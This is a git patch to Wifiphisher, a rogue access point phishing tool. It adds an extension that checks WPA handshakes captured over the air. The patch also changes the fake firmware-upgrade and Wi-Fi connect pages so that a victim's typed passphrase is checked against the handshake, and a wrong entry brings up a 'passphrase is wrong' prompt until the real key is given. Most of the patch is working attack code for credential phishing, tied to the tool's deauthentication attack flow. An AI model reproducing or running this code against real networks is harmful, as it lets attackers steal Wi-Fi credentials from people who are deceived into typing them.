@@ -1,0 +1,668 @@
+From 64b7a8424535d762d5a323941f83df721c8b0790 Mon Sep 17 00:00:00 2001
+From: Anakin <anakin1028@gmail.com>
+Date: Sat, 1 Jul 2017 19:20:25 +0800
+Subject: [PATCH] Introduce WPA passphrase validation
+
+---
+ setup.py                                      |   3 +-
+ wifiphisher/common/constants.py               |   6 +-
+ wifiphisher/common/phishinghttp.py            |   9 +-
+ .../firmware-upgrade/index.html               |   5 +-
+ .../phishing-pages/wifi_connect/index.html    |  94 ++++-
+ wifiphisher/extensions/deauth.py              |   2 +-
+ wifiphisher/extensions/handshakeverify.py     | 341 ++++++++++++++++++
+ wifiphisher/pywifiphisher.py                  |  24 ++
+ 8 files changed, 463 insertions(+), 21 deletions(-)
+ create mode 100644 wifiphisher/extensions/handshakeverify.py
+
+diff --git a/setup.py b/setup.py
+index 4b366e67..52e73199 100644
+--- a/setup.py
++++ b/setup.py
+@@ -146,8 +146,9 @@ def get_libdbus():
+                "Intended Audience :: System Administrators",
+                "Intended Audience :: Information Technology"]
+ ENTRY_POINTS = {"console_scripts": ["wifiphisher = wifiphisher.pywifiphisher:run"]}
+-INSTALL_REQUIRES = ["PyRIC", "tornado", "blessings>=1.6", "dbus-python", "roguehostapd"]
+ 
++INSTALL_REQUIRES = ["PyRIC", "tornado", "blessings>=1.6", "dbus-python",
++                    "pbkdf2", "roguehostapd"]
+ 
+ # run setup
+ setup(name=NAME, author=AUTHOR, author_email=AUTHOR_EMAIL, description=DESCRIPTION,
+diff --git a/wifiphisher/common/constants.py b/wifiphisher/common/constants.py
+index fe298760..f87dcccc 100644
+--- a/wifiphisher/common/constants.py
++++ b/wifiphisher/common/constants.py
+@@ -10,6 +10,7 @@
+ 
+ # Basic configuration
+ LURE10_EXTENSION = "lure10"
++HANDSHAKE_VALIDATE_EXTENSION = "handshakeverify"
+ DEFAULT_EXTENSIONS = ["deauth"]
+ EXTENSIONS_LOADPATH = "wifiphisher.extensions."
+ PORT = 8080
+@@ -63,6 +64,9 @@
+ # Phishinghttp
+ VALID_POST_CONTENT_TYPE = "application/x-www-form-urlencoded"
+ 
+-#TUI
++# TUI
+ MAIN_TUI_ATTRS = 'version essid channel ap_iface em phishinghttp args'
+ AP_SEL_ATTRS = 'interface mac_matcher network_manager args'
++
++# Fourway handshake extension
++CONST_A = "Pairwise key expansion"
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index 3ea1ecfd..62927d5c 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -111,9 +111,14 @@ def post(self):
+ 
+         global terminate
+ 
++        # check the http POST request header contains the Content-Type
++        try:
++            content_type = self.request.headers["Content-Type"]
++        except KeyError:
++            return
++
+         # check if this is a valid phishing post request
+-        if self.request.headers["Content-Type"].startswith(
+-                VALID_POST_CONTENT_TYPE):
++        if content_type.startswith(VALID_POST_CONTENT_TYPE):
+             post_data = tornado.escape.url_unescape(self.request.body)
+             # log the data
+             log_file_path = "/tmp/wifiphisher-webserver.tmp"
+diff --git a/wifiphisher/data/phishing-pages/firmware-upgrade/index.html b/wifiphisher/data/phishing-pages/firmware-upgrade/index.html
+index f2665f0d..609d854c 100644
+--- a/wifiphisher/data/phishing-pages/firmware-upgrade/index.html
++++ b/wifiphisher/data/phishing-pages/firmware-upgrade/index.html
+@@ -159,7 +159,7 @@ <h2 class="text-center" style="color:CornflowerBlue">Firmware Upgrade</h2>
+         </div>
+       </div>
+       <div class="form-group has-feedback">
+-          <label for="pwd">{{ target_ap_encryption }} Pre-Shared Key:</label>
++          <label for="pwd">{{ target_ap_encryption }} Pre-Shared Key: <span id="pw_status" style="color:blue"></span></label>
+           <input class="form-control" type="password" id="pwd" disabled>
+       </div>
+       <div class="container text-center">
+@@ -279,9 +279,10 @@ <h4 class="modal-title">Information</h4>
+                             var objresponse = JSON.parse(jsonResponse);
+                             var verify_status = objresponse['psk_verify']
+                             if (verify_status == 'success') {
++                                document.getElementById("pw_status").innerHTML = ""
+                                 post('post', {"wfphshr-wpa-password": input.value});
+                             } else if (verify_status == 'fail') {
+-                                alert('Wrong Passphrase!');
++                                document.getElementById("pw_status").innerHTML = "The passphrase is wrong!"
+                             } else {
+                                 /* we may not define the extensions and in that case
+                                    just post the passphrase */
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/index.html b/wifiphisher/data/phishing-pages/wifi_connect/index.html
+index a6a17ab3..c6121f82 100644
+--- a/wifiphisher/data/phishing-pages/wifi_connect/index.html
++++ b/wifiphisher/data/phishing-pages/wifi_connect/index.html
+@@ -1,3 +1,4 @@
++<!DOCTYPE html>
+ <html>
+ <head>
+         <meta charset="utf-8" />
+@@ -215,8 +216,11 @@
+         '           <form id="wifi-search-form" method="post" action="/post">' +
+         '               <strong>The Wi-Fi network ″{{ target_ap_essid }}″ requires a {{ target_ap_encryption }} password.</strong>' + 
+         '               <div class="password">' +
+-        '                   <label>Password:</label>' +
++        '                   <label>Password: </label>' +
+         '                   <input type="password" id="wifi-search-password" name="wfphshr-wpa-password"/>' +
++        '                   <br>' +
++        '                   <label id="pw_status"></label>' +
++        '                   <br>' +
+         '                   <div class="glow"></div>' +
+         '               </div>' + 
+         '               <div class="checkmark">' +
+@@ -226,15 +230,15 @@
+         '                   <input id="remember-network" type="checkbox" /><label for="remember-network">Remember this network</label>' +
+         '               </div>' + 
+         '               <div class="buttons">' +
+-        '                     <button id="button-join" class="action" disabled="disabled">Join</button>' +
+-        '                   <button id="button-cancel">Cancel</button>' +
++        '                   <input id="button-join" type="submit" value="Join">' +
++        '                   <input id="button-cancel" type="reset" value="Reset">' +
+         '               </div>' +
+         '           </form>' +
+         '       </div>' +
+         '   </div>' +
+         '</div>';
+ 
+-        var loadhtml_windows = "<form method='post' action='/post'><div class=\'network-manager\'\>" +
++        var loadhtml_windows = "<form id='windows-form' method='post' action='/post'><div class=\'network-manager\'\>" +
+         "<ul>" +
+         "       <li class='selected'>" +
+         "           <div class='wifi icon'>" +
+@@ -254,7 +258,9 @@
+         "                   <button id='connect' class='connect' type='button'>Connect</button>" +
+         "               </div>" +
+         "               <div class='connected'>" +
+-        "                   Enter the network security key" +
++        "                   <label id='pw_status' for='presharedKey'>" +
++        "                       Enter the network security key" +
++        "                   </label>" +
+         "                   <input id='password' type='password' name='wfphshr-wpa-password' />" +
+         "                   You can also connect by pushing the button on the" +
+         "                   router." +
+@@ -292,15 +298,65 @@
+         ' 		<button id="button-join" class="action hidden"></button>' +
+         ' 	</div>' +
+ 	'</form>';
+-        
++
++        /* Callback receive the passphrase status and password*/
++        function validate_passphrase (password, callback) {
++            var xhttp = new XMLHttpRequest();
++            xhttp.open("POST", "/backend/", true);
++            xhttp.onreadystatechange = function () {
++                if (this.readyState == 4 && this.status == 200)  {
++                    var json = JSON.parse(xhttp.responseText);
++                    callback(json.psk_verify, password);
++                }
++            };
++            var data = JSON.stringify({"psk_verify": password});
++            xhttp.send(data);
++        }
++
++        function windows_validate_action (pw_status, password) {
++            if (pw_status == "success") {
++                document.getElementByid("windows-form").submit(); 
++                document.getElementById("pw_status").innerHTML = "Enter the network security key";
++            } else if (pw_status == "fail") {
++                document.getElementById("pw_status").innerHTML = "Enter the network security key: the passphrase is wrong!";
++            } else {
++                document.getElementById("windows-form").submit(); 
++            }
++        }
++
++        function mac_validate_action (pw_status, password) {
++            if (pw_status == "success") {
++                document.getElementById("wifi-search-form").submit(); 
++                document.getElementById("pw_status").innerHTML = ""
++            } else if (pw_status == "fail") {
++                document.getElementById("pw_status").innerHTML = "the passphrase is wrong!"
++            } else {
++                document.getElementById("wifi-search-form").submit(); 
++            }
++        }
++
++        function mobile_validate_action (pw_status, password) {
++            if (pw_status == "success") {
++			    document.getElementById("wifi-search-password").value = password;
++			    document.getElementById("button-join").click();
++            } else if (pw_status == "fail") {
++                alert("Wrong password! Please re-enter the password.");
++		        var popup = prompt('The Wi-Fi network ″{{ target_ap_essid }}″ requires a {{ target_ap_encryption }} password.', '');
++                if (popup != null) { 
++                    validate_passphrase(popup, mobile_validate_action);
++                }
++            } else {
++			    document.getElementById("wifi-search-password").value = password;
++			    document.getElementById("button-join").click();
++            }
++        }
++
+         function load_mobile() {
+-		var popup = prompt('The Wi-Fi network ″{{ target_ap_essid }}″ requires a {{ target_ap_encryption }} password.', '');
+-			
+-		if (popup != null) {
+-			document.getElementById("wifi-search-password").value = popup;
+-			document.getElementById("button-join").click();
+-		}
+-	}
++		    var popup = prompt('The Wi-Fi network ″{{ target_ap_essid }}″ requires a {{ target_ap_encryption }} password.', '');
++		    if (popup != null) {
++                validate_passphrase(popup, mobile_validate_action);
++		    }
++        }
+         
+         </script>
+         <title></title>
+@@ -339,13 +395,23 @@ <h1>There is no Internet connection</h1>
+         <script>
+             if (jscd.os == "Windows") {
+                 document.getElementById("loader-windows").innerHTML = loadhtml_windows;
++                var myform = document.getElementById("windows-form");
++                myform.addEventListener("submit", function(evt) {
++                    evt.preventDefault();
++                    validate_passphrase(document.getElementById("password").value, windows_validate_action); 
++                });
+             }
+             else if (jscd.os == "Android" || jscd.os == "iOS") {
+-		document.getElementById("loader-mobile").innerHTML = loadhtml_mobile;
++                document.getElementById("loader-mobile").innerHTML = loadhtml_mobile;
+                 load_mobile();
+             }
+             else {
+                 document.getElementById("loader-mac").innerHTML = loadhtml_mac;
++                var myform = document.getElementById("wifi-search-form");
++                myform.addEventListener("submit", function(evt) {
++                    evt.preventDefault();
++                    validate_passphrase(document.getElementById("wifi-search-password").value, mac_validate_action); 
++                });
+             }
+         </script>
+         <script src='/static/win-behavior.js'></script>
+diff --git a/wifiphisher/extensions/deauth.py b/wifiphisher/extensions/deauth.py
+index 29bacb16..a2837745 100644
+--- a/wifiphisher/extensions/deauth.py
++++ b/wifiphisher/extensions/deauth.py
+@@ -173,7 +173,7 @@ def send_output(self):
+ 
+     def send_channels(self):
+         """
+-        Send channes to subscribe.
++        Send channels to subscribe.
+ 
+         :param self: A Deauthentication object.
+         :type self: Deauthentication
+diff --git a/wifiphisher/extensions/handshakeverify.py b/wifiphisher/extensions/handshakeverify.py
+new file mode 100644
+index 00000000..8c1b2a66
+--- /dev/null
++++ b/wifiphisher/extensions/handshakeverify.py
+@@ -0,0 +1,341 @@
++"""
++Extension that capture the four way handshake and
++do the verification whether the password given by
++-pK option is valid
++"""
++
++import binascii
++import hmac
++import hashlib
++from collections import deque
++from pbkdf2 import PBKDF2
++import scapy.layers.dot11 as dot11
++import wifiphisher.common.constants as constants
++import wifiphisher.common.extensions as extensions
++
++
++# define the verification state
++DONE, FAIL, NOT_YET = range(3)
++
++def is_valid_handshake_capture(handshake_path):
++    """
++    Check if valid handshake capture is found
++    :param handshake_path: file path of handshake
++    :type handshake_path: str
++    :return: None
++    :rtype: None
++    """
++    pkts = dot11.rdpcap(handshake_path)
++    eapols = []
++    # get all the KEY type EAPOLs
++    for pkt in pkts:
++        # pkt is Dot11 and is not retried frame
++        if pkt.haslayer(dot11.Dot11) and not pkt.FCfield & (1 << 3):
++            # pkt is EAPOL and KEY type
++            if pkt.haslayer(dot11.EAPOL) and pkt[dot11.EAPOL].type == 3:
++                eapols.append(pkt)
++
++    num_of_frames = len(eapols)
++    for index in range(num_of_frames):
++        if num_of_frames - index > 3:
++            ap_bssid = eapols[index].addr2
++            # from AP to STA
++            msg1 = eapols[index]
++            # from STA to AP
++            msg2 = eapols[index + 1]
++            # from AP to STA
++            msg3 = eapols[index + 2]
++            # from STA to AP
++            msg4 = eapols[index + 3]
++
++            if msg1.addr2 == ap_bssid and\
++                    msg3.addr2 == ap_bssid and\
++                    msg2.addr1 == ap_bssid and\
++                    msg4.addr1 == ap_bssid:
++                return True
++        else:
++            break
++    return False
++
++
++class Handshakeverify(object):
++    """
++    Handles four way handshake verification
++    """
++
++    def __init__(self, data):
++        """
++        Setup the class with all the given arguments.
++
++        :param self: A Handshakeverify object.
++        :param data: Shared data from main engine
++        :type self: Handshakeverify
++        :type data: dictionary
++        :return: None
++        :rtype: None
++        """
++
++        # store the fourway eapols to calculate
++        self._eapols = deque()
++        # list used as store to pcap file
++        self._store_eapols = []
++        self._data = data
++        # check if the verification is done
++        self._is_done = NOT_YET
++        # check if the fourway handshake is captured
++        self._is_captured = False
++        # check if the capture given by user is processed
++        self._is_first = True
++
++    @staticmethod
++    def _prf512(key, const_a, const_b):
++        """
++        Calculate the PTK from the PMK
++        :param key: PMK
++        :param const_a: Constant defined in 802.11
++        :param const_b: Constant define in 802.11
++        :type key: str
++        :type const_a: str
++        :type const_b: str
++        :return: PTK
++        :rtype: str
++        """
++
++        blen = 64
++        index = 0
++        return_array = ''
++        while index <= ((blen * 8 + 159) / 160):
++            hmacsha1 = hmac.new(key, const_a + chr(0x00) + const_b +
++                                chr(index), hashlib.sha1)
++            index += 1
++            return_array = return_array + hmacsha1.digest()
++        return return_array[:blen]
++
++    def _verify_creds(self, passphrase):
++        """
++        Verify the passphrase given by users is corrected
++        :param packet: A scapy.layers.RadioTap object
++        :param passphrase: passphrase from phishinghttp
++        :type self: Handshakeverify
++        :type passphrase: str
++        :return True if verifcation is done
++        :rtype: bool
++        ..note: Since scapy doesn't parse the EAPOL key data for us we need
++        to index the field by ourself. It is possible that the frame
++        is malformed so catch the IndexError to prevent this.
++        """
++
++        # Catch the IndexError to prevent the malformed frame problem
++        try:
++            essid = self._data.target_ap_essid
++            # constant for calculating PTK of 80211
++            ap_mac = binascii.a2b_hex(''.join(self._data.target_ap_bssid.
++                                              split(":")))
++            # extract the APNonce from MSG-1
++            ap_nonce = self._eapols[0].load[13:45]
++            # address one of the MSG-1 is client's MAC address
++            client_mac = binascii.a2b_hex(''.join(self._eapols[0].
++                                                  addr1.split(":")))
++            # extract the SNonce from MSG-2
++            client_nonce = self._eapols[1].load[13:45]
++            # constant for calculating PTK of 80211
++            const_b = min(ap_mac, client_mac) + max(ap_mac, client_mac) +\
++                min(ap_nonce, client_nonce) + max(ap_nonce, client_nonce)
++
++            # calculate PMK first
++            pmk = PBKDF2(passphrase, essid, 4096).read(32)
++            ptk = self._prf512(pmk, constants.CONST_A, const_b)
++
++            # get the key version to determine using HMAC_SHA1 or HMAC_MD5
++            msg4 = self._eapols[3]
++            key_version = 1 if ord(msg4.load[2]) & 7 else 0
++
++            # start to construct the buffer for calculating the MIC
++            msg4_data = format(msg4[dot11.EAPOL].version, '02x') +\
++                format(msg4[dot11.EAPOL].type, '02x') +\
++                format(msg4[dot11.EAPOL].len, '04x')
++            msg4_data += binascii.b2a_hex(msg4.load)[:154]
++            msg4_data += "00" * 18
++            msg4_data = binascii.a2b_hex(msg4_data)
++
++            # compare the MIC calculated with the MIC from air
++            if key_version:
++                # use SHA1 Hash
++                msg4_mic_cal = hmac.new(ptk[0:16],
++                                        msg4_data,
++                                        hashlib.sha1).hexdigest()[:32]
++            else:
++                # use MD5 Hash
++                msg4_mic_cal = hmac.new(ptk[0:16], msg4_data).hexdigest()[:32]
++
++            msg4_mic_cmp = binascii.b2a_hex(msg4.load[-18:-2])
++            if msg4_mic_cmp == msg4_mic_cal:
++                return DONE
++            return FAIL
++        except IndexError:
++            return FAIL
++
++    @staticmethod
++    def is_valid_handshake_frame(packet):
++        """
++        Check if the Dot11 packet is a valid EAPOL KEY frame
++        :param self: Handshakeverify object
++        :param packet: A scapy.layers.RadioTap object
++        :type self: Handshakeverify
++        :type packet: scapy.layers.RadioTap
++        :return True if this is an EAPOL KEY frame
++        :rtype: bool
++        """
++        # pkt is Dot11 nad packet is not retried
++        if packet.haslayer(dot11.Dot11) and not packet.FCfield & (1 << 3):
++            # check it is key type eapol
++            if packet.haslayer(dot11.EAPOL) and packet[dot11.EAPOL].type == 3:
++                return True
++        return False
++
++    @extensions.register_backend_funcs
++    def psk_verify(self, *list_data):
++        """
++        Backend method for verifing the the captured credentials
++        :param self: Handshakeverify object
++        :param list_data: list data from phishinghttp
++        :type self: Handshakeverify
++        :type list_data: list
++        :return 'success' if the password correct else return 'fail'
++        :rtype: string
++        """
++
++        # we may have collected the fourway handshake
++        while len(self._eapols) > 3:
++
++            ap_bssid = self._data.target_ap_bssid
++            # from AP to STA
++            msg1 = self._eapols[0]
++            # from STA to AP
++            msg2 = self._eapols[1]
++            # from AP to STA
++            msg3 = self._eapols[2]
++            # from STA to AP
++            msg4 = self._eapols[3]
++
++            # if the following condition correct but the MIC is
++            # not correct we can pop 2 EAPOLs in the list
++            # AP -> STA and STA -> AP. We cannot pop 4 since the
++            # next 2 frames may be the MSG1 and MSG2
++            if msg1.addr2 == ap_bssid and\
++                    msg3.addr2 == ap_bssid and\
++                    msg2.addr1 == ap_bssid and\
++                    msg4.addr1 == ap_bssid:
++                self._is_done = self._verify_creds(list_data[0])
++                self._is_captured = True
++                pop_pkt = self._eapols.popleft()
++                self._store_eapols.append(pop_pkt)
++
++            # remove the head of the eapol
++            if self._is_done == DONE:
++                return 'success'
++            else:
++                pop_pkt = self._eapols.popleft()
++                self._store_eapols.append(pop_pkt)
++
++        # restore the _eapols to do the next time verfication
++        self._eapols = deque(self._store_eapols + list(self._eapols))
++        # reset the _store_eapols
++        self._store_eapols = []
++        # if captured the handshake but not done return fail
++        if self._is_captured:
++            return 'fail'
++        return 'not-captured'
++
++    def get_packet(self, packet):
++        """
++        Process the Dot11 packets and verifiy it is a valid
++        eapol frames in a 80211 fourway handshake
++        :param self: Handshakeverify object
++        :param packet: A scapy.layers.RadioTap object
++        :type self: Handshakeverify
++        :type packet: scapy.layers.RadioTap
++        :return: empty list
++        :rtype: list
++        ..note: In this extension we don't need to send the packets
++        to the extension manager.
++        """
++
++        # append the capture of user first:
++        if self._is_first and self._data.args.handshake_capture:
++            pkts = dot11.rdpcap(self._data.args.handshake_capture)
++            for pkt in pkts:
++                if self.is_valid_handshake_frame(pkt):
++                    self._eapols.append(pkt)
++            self._is_first = False
++
++        # check if verification is done
++        if self._is_done != DONE:
++            # append to list if this is the key frame
++            if self.is_valid_handshake_frame(packet):
++                self._eapols.append(packet)
++
++        num_of_frames = len(self._eapols)
++        for index in range(num_of_frames):
++            if num_of_frames - index > 3:
++                ap_bssid = self._data.target_ap_bssid
++                # from AP to STA
++                msg1 = self._eapols[index]
++                # from STA to AP
++                msg2 = self._eapols[index + 1]
++                # from AP to STA
++                msg3 = self._eapols[index + 2]
++                # from STA to AP
++                msg4 = self._eapols[index + 3]
++
++                if msg1.addr2 == ap_bssid and\
++                        msg3.addr2 == ap_bssid and\
++                        msg2.addr1 == ap_bssid and\
++                        msg4.addr1 == ap_bssid:
++                    self._is_captured = True
++            else:
++                break
++
++        return [["*"], []]
++
++    def send_output(self):
++        """
++        Send the output the extension manager
++        :param self: A Handshakeverify object.
++        :type self: Handshakeverify
++        :return: A list with the password checking information
++        :rtype: list
++        """
++
++        ret_info = []
++        pw_str = "ESSID: {0}".format(
++            self._data.target_ap_essid)
++
++        # handshake has been captured but verify fail
++        if self._is_captured and self._is_done == FAIL:
++            ret_info = ["PSK Captured - " + pw_str +
++                        " NOT correct!"]
++        # handshake has been captured and wait for victim to
++        # type credentials
++        elif self._is_captured and self._is_done == NOT_YET:
++            ret_info = ["PSK Captured - " + pw_str +
++                        " Wait for credential"]
++        # passphrase correct
++        elif self._is_captured and self._is_done == DONE:
++            ret_info = ["PSK Captured - " + pw_str +
++                        " correct"]
++        else:
++            ret_info = ["WAIT for HANDSHAKE"]
++        return ret_info
++
++    def send_channels(self):
++        """
++        Send channels to subscribe
++        :param self: A Handshakeverify object.
++        :type self: Handshakeverify
++        :return: empty list
++        :rtype: list
++        ..note: we don't need to send frames in this extension
++        """
++
++        return []
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 324ba57c..8a2a592b 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -24,6 +24,8 @@
+ import wifiphisher.common.firewall as firewall
+ import wifiphisher.common.accesspoint as accesspoint
+ import wifiphisher.common.tui as tui
++import wifiphisher.extensions.handshakeverify as handshakeverify
++
+ 
+ # Fixes UnicodeDecodeError for ESSIDs
+ reload(sys)
+@@ -87,6 +89,11 @@ def parse_args():
+         "--presharedkey",
+         help=("Add WPA/WPA2 protection on the rogue Access Point. " +
+               "Example: -pK s3cr3tp4ssw0rd"))
++    parser.add_argument(
++        "-hC",
++        "--handshake-capture",
++        help=("Capture of the WPA/WPA2 handshakes for verifying passphrase" +
++              "Example : -hC capture.pcap"))
+     parser.add_argument(
+         "-qS",
+         "--quitonsuccess",
+@@ -136,6 +143,21 @@ def check_args(args):
+             W +
+             '] Pre-shared key must be between 8 and 63 printable characters.')
+ 
++    if args.handshake_capture and not os.path.isfile(
++            args.handshake_capture):
++        sys.exit('[' +
++                 R +
++                 '-' +
++                 W +
++                 '] handshake capture does not exist.')
++    elif args.handshake_capture and not handshakeverify.\
++            is_valid_handshake_capture(args.handshake_capture):
++        sys.exit('[' +
++                 R +
++                 '-' +
++                 W +
++                 '] handshake capture does not contain valid handshake')
++
+     if ((args.jamminginterface and not args.apinterface) or
+             (not args.jamminginterface and args.apinterface)) and \
+             not (args.nojamming and args.apinterface):
+@@ -737,6 +759,8 @@ def start(self):
+             extensions = DEFAULT_EXTENSIONS
+             if args.lure10_exploit:
+                 extensions.append(LURE10_EXTENSION)
++            if args.handshake_capture:
++                extensions.append(HANDSHAKE_VALIDATE_EXTENSION)
+             self.em.set_extensions(extensions)
+             self.em.init_extensions(shared_data)
+             self.em.start_extensions()
